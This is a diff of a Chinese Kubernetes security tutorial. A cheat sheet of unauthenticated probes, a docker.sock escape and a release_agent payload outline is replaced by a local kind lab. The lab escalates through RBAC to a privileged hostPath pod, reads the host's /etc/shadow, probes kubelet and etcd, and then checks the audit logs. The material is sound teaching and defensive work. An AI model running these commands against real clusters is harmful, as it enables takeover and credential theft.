@@ -1,142 +1,197 @@
 Kubernetes 攻击面
 ========================================
 
-简介
+本节导学
 ----------------------------------------
-Kubernetes 的安全模型建立在“组件之间互不信任”之上：API Server 负责认证与准入，kubelet 负责节点上的 Pod 生命周期，etcd 保存全部状态，ServiceAccount 为工作负载提供身份。
+学完这一节，你能在一个干净的集群里回答三个问题：这个低权限 ServiceAccount 能做什么、从它能走到哪一步、走到最后一步时宿主机会不会一起失守。你会用 kind 在本地起一个集群，从"只有 ``get pods``"的身份出发，走完一条从 RBAC 提权到容器逃逸的完整链路。
 
-攻击者通常从两个方向进入：一是从外部打暴露的 API Server、kubelet、Dashboard、Ingress；二是从容器内部利用过大的 ServiceAccount 权限、可逃逸的配置或宿主机挂载横向到集群。
+前置知识来自 ``basic/os`` 的 Linux 权限与 ``k8s/conception`` 的集群组件。真实工作中这一步对应两件事：云上拿到一个 Pod shell 之后的权限评估，以及集群上线前的 RBAC 复核。
 
-入口面
+原理
 ----------------------------------------
-- API Server：6443 端口，未开启匿名认证时可被直接读写；``--anonymous-auth=true`` 与宽松 RBAC 是常见组合
-- kubelet：10250（认证）与 10255（只读、通常已禁用），可执行命令与读取 Pod 信息
-- etcd：2379/2380，未启用双向 TLS 时可直接读写全部集群状态
-- Dashboard、Metrics Server、Prometheus、Argo CD、Kubeflow 等附加组件的历史未授权漏洞
-- Ingress / NodePort / LoadBalancer 暴露的业务应用
-- 云厂商托管集群的元数据与凭据接口
+Kubernetes 的安全模型建立在"组件之间互不信任"之上：API Server 负责认证与准入，kubelet 管节点上的 Pod 生命周期，etcd 保存全部状态，ServiceAccount 为工作负载提供身份。任何请求都要先回答"你是谁"，再回答"你能做什么"，前者靠证书、令牌或 OIDC，后者靠 RBAC。
+
+类比是一栋写字楼：API Server 是物业前台，每个租户进来先刷卡（认证），前台查一张权限表决定能不能进某层某间（RBAC），保洁和维修（kubelet）各有自己的钥匙，而配电间（etcd）里放着所有人的门禁记录。
+
+因果链是这样的：集群里"身份"是一张可以复制的令牌，默认挂在每个 Pod 的固定路径上。一旦某个令牌被打到，攻击者就获得了这个工作负载的全部 API 权限；而如果这个身份又能读 Secret、能建 Pod，权限就会自我放大——读到别人的令牌，或建一个特权 Pod 把宿主拉进来。提权不是靠一个漏洞，而是靠一条"动词加资源"的组合。
+
+分类与判断
+----------------------------------------
+按攻击者所处位置分四类，每类的判据：
+
+- 入口面：API Server（6443）、kubelet（10250）、etcd（2379）、Dashboard 与 Ingress。判据是未带凭据的 ``curl`` 是否返回 200 而不是 401/403。
+- 身份面：Pod 内的 ServiceAccount 令牌、``.kube/config`` 泄露、云上节点角色。判据是 ``kubectl auth can-i --list`` 输出里有没有写动作或读 Secret。
+- 隔离面：``privileged``、``hostPath``、``hostPID``、危险 capability、runtime socket。判据是 ``kubectl get pod -o yaml`` 的 ``securityContext`` 与 ``volumes``。
+- 持久化面：DaemonSet、准入 Webhook、CRD 加 Controller、静态 Pod、CronJob。判据是"这个对象能不能在无人干预下反复重建"。前三类是"进去"的方式，这一类是"留下"的方式，演练常漏掉它。
+
+前置知识速查
+----------------------------------------
+- 看身份：``kubectl auth whoami``，或在 Pod 内读 ``/var/run/secrets/kubernetes.io/serviceaccount/token``。
+- 看权限：``kubectl auth can-i --list``，输出按资源分组，``*`` 表示通配。
+- 看绑定关系：``kubectl get rolebinding,clusterrolebinding -A -o wide``。
+- 看 Pod 配置：``kubectl get pod POD -o yaml | grep -A20 securityContext``。
+- 直接调 API：``curl -k -H "Authorization: Bearer TOKEN" https://TARGET:6443/api/v1/namespaces/default/pods``；审计日志重点看 ``verb`` 与 ``user.username`` 两列。
+
+环境准备
+----------------------------------------
+本地用 kind 起一个多节点集群，起停都在一分钟内，适合反复做实验。
 
 ::
 
-    # API Server 未授权探测
-    curl -k https://TARGET:6443/api/v1/pods
-    curl -k https://TARGET:6443/api/v1/secrets
-    kubectl --server=https://TARGET:6443 --insecure-skip-tls-verify get pods -A
+    kind create cluster --name lab --config kind-multi.yaml   # 一控制面加两工作节点
+    kubectl get nodes && kubectl cluster-info
+    go install github.com/aquasecurity/kube-hunter@latest
+    # CDK 从 release 页取对应架构的二进制，只在自己的集群里跑
 
-    # kubelet 只读与命令执行
-    curl -k https://TARGET:10250/pods
-    curl -k https://TARGET:10250/run/NAMESPACE/POD/CONTAINER -d "cmd=id"
+应看到：三个节点全部 ``Ready``，``cluster-info`` 指向 ``https://127.0.0.1:PORT``。``PORT`` 由 kind 自动分配，用 ``kubectl config view`` 查看；节点的 ``kind`` 配置项写在 ``kind-multi.yaml`` 里，``role`` 依次为 control-plane、worker、worker。
 
-    # etcd 直读
-    etcdctl --endpoints=http://TARGET:2379 get / --prefix --keys-only | head -50
-
-ServiceAccount 与令牌
+分步实操
 ----------------------------------------
-每个 Pod 默认挂载 ``/var/run/secrets/kubernetes.io/serviceaccount/token``，这个 JWT 就是工作负载的身份。新版集群支持令牌投影（Projected Token），带 ``audience`` 与过期时间。
-
-排查要点：
-
-- 是否设置了 ``automountServiceAccountToken: false``
-- 令牌是否被应用日志、错误页、调试接口输出
-- 令牌对应的 RoleBinding 权限是否过大
-- 是否能被 SSRF 读到（云上容器内访问元数据或本机文件）
+第一步：建立一个零权限身份
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+先造一个"只能看自己命名空间 Pod"的身份，后面所有提权动作都从它出发。
 
 ::
 
+    kubectl create namespace lab
+    kubectl -n lab create serviceaccount low
+    kubectl -n lab create role podreader --verb=get,list --resource=pods
+    kubectl -n lab create rolebinding low-podreader --role=podreader --serviceaccount=lab:low
+
+    kubectl -n lab run probe --image=alpine:3.20 --restart=Never \
+      --overrides='{"spec":{"serviceAccountName":"low"}}' -- sleep 3600
+    kubectl -n lab get pod probe
+
+应看到：``probe`` 处于 ``Running``。这个 Pod 就是我们的"立足点"，令牌自动挂在固定路径上。
+
+第二步：从 Pod 内看清自己的权限
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+::
+
+    kubectl -n lab exec -it probe -- sh
+    # 容器内
     TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
-    kubectl --token="$TOKEN" --server=https://kubernetes.default.svc \
-            --certificate-authority=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt auth can-i --list
+    APISERVER=https://kubernetes.default.svc
+    CACERT=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
 
-RBAC 提权路径
-----------------------------------------
-拿到一个低权限身份后，可以关注这些“能升级权限”的动词与资源组合：
+    kubectl --token="$TOKEN" --server=$APISERVER --certificate-authority=$CACERT auth can-i --list
 
-- ``secrets get/list``：直接读取其他 ServiceAccount 的令牌与敏感配置
-- ``pods create``：创建带 ``hostPath`` 或高权限 ServiceAccount 的 Pod
-- ``pods/exec``：在已有高权限 Pod 中执行命令
-- ``serviceaccounts token``：为其他服务账号签发令牌
-- ``impersonate``：以其他用户/组身份发起请求
-- ``bind`` / ``escalate``：直接绑定已有高权限角色
-- ``nodes/proxy``：绕过 API Server 直接调用 kubelet
-- ``certificatesigningrequests approve``：签发客户端证书
-- ``mutatingwebhookconfigurations`` / ``validatingwebhookconfigurations``：注入准入逻辑
-- ``daemonsets create``：在每个节点上落地容器
+应看到：输出里只有 ``pods`` 的 ``get``、``list``，其余是 ``selfsubjectaccessreviews`` 一类只读元操作。判读要点是"有没有 Secret、有没有 create"，这两项决定后面能不能自己放大权限。
+
+第三步：直接调 API 确认边界
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+::
+
+    curl -s --cacert $CACERT -H "Authorization: Bearer $TOKEN" \
+      $APISERVER/api/v1/namespaces/lab/pods | head -20
+
+    curl -s -o /dev/null -w "%{http_code}\n" --cacert $CACERT \
+      -H "Authorization: Bearer $TOKEN" $APISERVER/api/v1/namespaces/lab/secrets
+
+应看到：第一条返回 Pod 列表 JSON；第二条返回 ``403``。这个 403 就是"提权的起点"——它说明设计上不允许，而不是不可能。
+
+第四步：RBAC 提权的两条真实路径
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+路径一，读 Secret 拿到别人的令牌。假设这个身份被误授了 ``secrets get``：
 
 ::
 
-    kubectl auth can-i --list
-    kubectl-who-can create pods --all-namespaces
+    kubectl -n lab create role secretreader --verb=get,list --resource=secrets
+    kubectl -n lab create rolebinding low-secretreader --role=secretreader --serviceaccount=lab:low
+    # 回到容器内
+    kubectl --token="$TOKEN" --server=$APISERVER --certificate-authority=$CACERT \
+      -n lab get secrets -o jsonpath='{.items[*].metadata.name}'
 
-容器逃逸
-----------------------------------------
-逃逸的本质是“容器与宿主机之间的隔离被配置或漏洞削弱”。常见条件：
+应看到：列出该命名空间全部 Secret，包括其他工作负载的 ServiceAccount 令牌。把这些令牌拿去 ``auth can-i --list``，通常会看到一个权限更大的身份——这就是"权限自我放大"。
 
-- ``privileged: true``：几乎等同宿主机 root
-- ``hostPath`` 挂载敏感路径：``/``、``/etc``、``/var/lib/kubelet``、``/var/run/docker.sock``
-- ``hostPID`` / ``hostNetwork``：可直接查看宿主机进程与网络
-- 挂载 ``/var/run/docker.sock`` 或 ``/run/containerd/containerd.sock``：通过运行时 API 起特权容器
-- 具备 ``CAP_SYS_ADMIN``：可以挂载文件系统、操作 cgroup
-- cgroup v1 ``release_agent``：写入命令后触发执行
-- ``/proc/sys/kernel/core_pattern``：核心转储路径可控导致命令执行
-- 内核漏洞：如容器相关的提权 CVE（评估内核版本与补丁状态）
-- runc / containerd 运行时漏洞：容器创建阶段被利用
+路径二，建 Pod 把宿主拉进来。若身份具备 ``pods create``：
 
 ::
 
-    # 判断是否在容器内
-    cat /proc/1/cgroup; ls -la /.dockerenv; capsh --print
+    kubectl -n lab create role podmaker --verb=create --resource=pods
+    kubectl -n lab create rolebinding low-podmaker --role=podmaker --serviceaccount=lab:low
 
-    # 通过 docker.sock 逃逸（挂载了 socket 的场景）
-    docker -H unix:///var/run/docker.sock ps
-    docker -H unix:///var/run/docker.sock run -v /:/host --privileged -it alpine chroot /host sh
+    # --privileged 是 kubectl run 的真实开关，hostPID 与 hostPath 用 overrides 补
+    kubectl -n lab run escape --image=alpine:3.20 --restart=Never --privileged \
+      --overrides='{"spec":{"hostPID":true,"volumes":[{"name":"h","hostPath":{"path":"/"}}],
+      "containers":[{"name":"escape","image":"alpine:3.20","command":["sleep","3600"],
+      "securityContext":{"privileged":true},"volumeMounts":[{"name":"h","mountPath":"/host"}]}]}}'
 
-    # cgroup v1 release_agent 思路（仅概念示意）
-    mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp
-    echo 1 > /tmp/cgrp/x/notify_on_release
-    echo "/payload.sh" > /tmp/cgrp/release_agent
+应看到：Pod 创建成功。这一步把集群权限问题转化成了节点权限问题：``/host`` 是宿主根目录，``hostPID`` 让 ``ps`` 能看到宿主进程。
 
-集群横向
+第五步：在特权 Pod 里确认逃逸成立
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+::
+
+    kubectl -n lab exec -it escape -- sh
+    head -1 /host/etc/shadow
+    ps aux | head -5
+    ls /host/etc/kubernetes/manifests
+
+应看到：能读宿主 ``shadow``；``ps`` 里出现节点上的系统进程；``manifests`` 目录存在（kind 节点上是静态 Pod 目录）。判读标准是"最严重的一条"：能写 ``/host/etc/kubernetes/manifests`` 就等于能在节点上拉起任意静态 Pod，属于完整失守。
+
+第六步：kubelet 与 etcd 两个旁路
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+即使 API Server 收紧，节点上的组件仍可能是入口。
+
+::
+
+    # kubelet 只读接口（未开启认证时）
+    curl -sk https://TARGET:10250/pods | head
+    # nodes/proxy 子资源可绕过 API Server 审计；etcd 未启用双向 TLS 时可直读全部状态
+    kubectl --token="$TOKEN" get --raw "/api/v1/nodes/NODE_NAME/proxy/pods" | head
+    ETCDCTL_API=3 etcdctl --endpoints=http://TARGET:2379 get /registry/secrets --prefix --keys-only | head
+
+应看到：kubelet 返回 Pod 列表说明认证没开；``nodes/proxy`` 能通说明这个身份的 Role 里带了 ``nodes/proxy``；etcd 能列 key 说明数据面完全暴露。判读时把这三条当成"独立入口"，而不是同一条链的延续。
+
+第七步：用工具做一遍交叉验证
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+::
+
+    kube-hunter --remote TARGET
+    kube-hunter --internal          # 在 Pod 内跑，从集群内部视角扫
+    ./cdk evaluate                  # 容器内评估：能力、挂载、socket、逃逸面
+
+应看到：``kube-hunter`` 按严重级别列出发现（如 ``Unauthenticated access to Kubelet``）；``cdk evaluate`` 输出一张"这个容器能做什么"的清单，包括是否有 docker.sock、是否 privileged。判读要点是"工具结论要被上一步的手工命令复现"，复现不了的就是误报。
+
+第八步：在审计日志里找到自己
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+::
+
+    grep -E '"verb":"(create|get|exec)"' audit.log | tail -5
+    grep '"resource":"secrets"' audit.log | tail -5
+
+应看到：``create pods``、``get secrets``、``pods/exec`` 三类事件都带 ``user.username`` 与来源 IP。判读标准是"每一次提权动作都能对上一条审计记录"，这条对不上，说明审计策略漏了该资源。
+
+验证与判读
 ----------------------------------------
-- 通过 etcd 直接读改集群状态（Secret、ConfigMap、RBAC）
-- 通过 kubelet 在各节点执行命令
-- 通过 CNI 与内置 DNS 发现服务，扫描集群内网段
-- 通过 Pod 访问云元数据拿到节点角色凭据，进而接管云账号
-- 通过 controller / operator 的凭据接管集群管理面
-- 通过镜像仓库：推送同名镜像并触发重新拉取
+按能力递增排出的判据序列：能读同命名空间 Secret → 能读他命名空间 Secret → 能建特权 Pod → 能写节点静态 Pod 目录 → 能触达 kubelet 或 etcd。走到第三级就已经是集群级风险。
 
-持久化
-----------------------------------------
-- DaemonSet：在全部节点落地容器
-- 准入 Webhook：对所有新 Pod 注入 sidecar 或修改安全上下文
-- CRD + Controller：以“合法组件”的形式长期驻留
-- 静态 Pod：写入 ``/etc/kubernetes/manifests``，由 kubelet 直接拉起
-- 替换业务镜像 tag，或篡改镜像仓库中的同名镜像
-- CronJob：定时回连
-- ServiceAccount 令牌外带后长期使用（注意令牌过期策略）
+失败先查三件事：``auth can-i`` 与真实请求是否一致（可能是聚合 API 或 webhook 在拦）；目标命名空间是否有 ResourceQuota 或 PodSecurity 拒绝（看 ``kubectl describe pod`` 的 Events）；节点上是否装了 SELinux/AppArmor 导致容器内命令静默失败。
 
-工具
+常见坑
 ----------------------------------------
-- ``kube-hunter``：攻击面扫描
-- ``kube-bench``：CIS 基线检查
-- ``kubescape``、``trivy``：配置与镜像扫描
-- ``kubectl-who-can``、``rakkess``：RBAC 可视化
-- ``Peirates``、``CDK``：容器内逃逸与横向辅助
-- ``k9s``：日常排查（也会暴露集群信息，注意权限）
+- 只在 default 命名空间做实验：RoleBinding 的作用域是命名空间，换个 namespace 结论就反了。
+- 把 ``auth can-i`` 当最终结论：它不覆盖聚合 API、不完全覆盖子资源，真实请求才算数。
+- 忽略 ``automountServiceAccountToken``：很多"没有权限"其实是因为令牌压根没挂进去。
+- 认为关闭匿名认证就安全：``nodes/proxy`` 与 kubelet 认证是两条独立的路。
+- 逃逸实验做完不清理：特权 Pod 留在集群里，等于自己埋了一个后门。
 
-防御建议
+练习
 ----------------------------------------
-- 关闭匿名认证，API Server 强制双向 TLS，kubelet 开启认证与授权（``Webhook`` 模式）
-- RBAC 最小化：避免 ``cluster-admin`` 滥用，禁用默认 ServiceAccount 的自动挂载
-- 启用 Pod Security Admission（``restricted`` 级别）或等效的 OPA / Kyverno 策略
-- 禁止 ``privileged``、限制 ``hostPath``、只读根文件系统、丢弃全部 capabilities 后按需添加
-- 网络策略（NetworkPolicy）默认拒绝，东西向按需放行
-- 审计日志开启并集中存储，重点关注 ``exec``、``create pods``、``get secrets``、``impersonate``
-- 镜像签名与准入校验，禁止 ``latest`` tag
-- 节点与运行时及时打补丁，宿主机的容器运行时 socket 不对业务 Pod 暴露
+1. 找出集群里所有能 ``get secrets`` 的 ServiceAccount，并列出各自的绑定来源。
+2. 只给 ``pods/exec`` 一个动词，构造一条提权链并说明每一步依赖。
+3. 用 ``kubectl-who-can`` 或 ``rakkess`` 复核你的实验集群，对比手工结论差异。
+4. 写一条 Kyverno 或 OPA 策略，拒绝所有 ``privileged`` 与 ``hostPath: /`` 的 Pod，并验证被拒。
+5. 组合题：一个身份同时有 ``serviceaccounts/token create`` 与 ``pods create``，说明它能否在无 Secret 读权限的情况下拿到集群管理员，给出判定依据。
+
+小结
+----------------------------------------
+集群攻击的主线是身份：令牌可复制、权限可放大、Pod 可把节点拉进来。判据看三点：能不能读 Secret、能不能建特权 Pod、能不能碰节点目录。防御对应三件事：令牌不自动挂载、RBAC 不给写与 Secret 的默认权限、准入层禁掉特权与宿主挂载。
 
 参考链接
 ----------------------------------------
 - `Kubernetes Security <https://kubernetes.io/docs/concepts/security/>`_
-- `Kubernetes Pod Security Standards <https://kubernetes.io/docs/concepts/security/pod-security-standards/>`_
+- `Pod Security Standards <https://kubernetes.io/docs/concepts/security/pod-security-standards/>`_
 - `kube-hunter <https://github.com/aquasecurity/kube-hunter>`_
 - `CDK <https://github.com/cdk-team/CDK>`_
